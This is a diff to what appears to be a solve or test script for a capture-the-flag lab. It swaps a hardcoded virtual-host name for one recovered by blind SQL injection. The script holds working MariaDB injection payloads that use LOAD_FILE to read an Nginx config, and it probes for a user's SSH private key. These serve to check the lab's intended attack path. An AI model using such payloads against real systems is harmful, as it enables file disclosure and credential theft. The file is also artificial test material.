@@ -137,11 +137,16 @@ def main():
     assert login_probe("' OR 1=1 -- -") == "1"
     marker = "' OR IF(LOCATE('preprod-marketing.trick.test',LOAD_FILE('/etc/nginx/http.d/trick.conf'))>0,1,0)=1 -- -"
     assert login_probe(marker) == "1", "MariaDB FILE read did not expose the actual Nginx vhost config"
-    # Only request the Marketing vhost after the SQLi/FILE oracle has confirmed
-    # that its hostname is present in the actual Nginx configuration.
-    marketing = http("preprod-marketing.trick.test", "/")
+    # Recover the hidden vhost name through the same blind SQLi/FILE oracle;
+    # do not hardcode it into the player path before the config has been read.
+    marketing_host = extract_blind(
+        "SUBSTRING_INDEX(SUBSTRING_INDEX(LOAD_FILE('/etc/nginx/http.d/trick.conf'),"
+        "'server_name ',-1),';',1)",
+        "preprod-marketing.trick.test",
+    )
+    marketing = http(marketing_host, "/")
     assert "Technology that moves your business forward" in marketing
-    print("PASS: SQLi/FILE discovery reveals the Marketing virtual host before it is accessed")
+    print("PASS: SQLi/FILE blind extraction discovered the Marketing vhost before it was accessed")
     negative = "' OR IF(LOCATE('not-a-vhost.invalid',LOAD_FILE('/etc/nginx/http.d/trick.conf'))>0,1,0)=1 -- -"
     assert login_probe(negative) == "3", "boolean false condition did not change the response"
     denied_key = "' OR IF(LOAD_FILE('/home/michael/.ssh/id_rsa') IS NULL,1,0)=1 -- -"
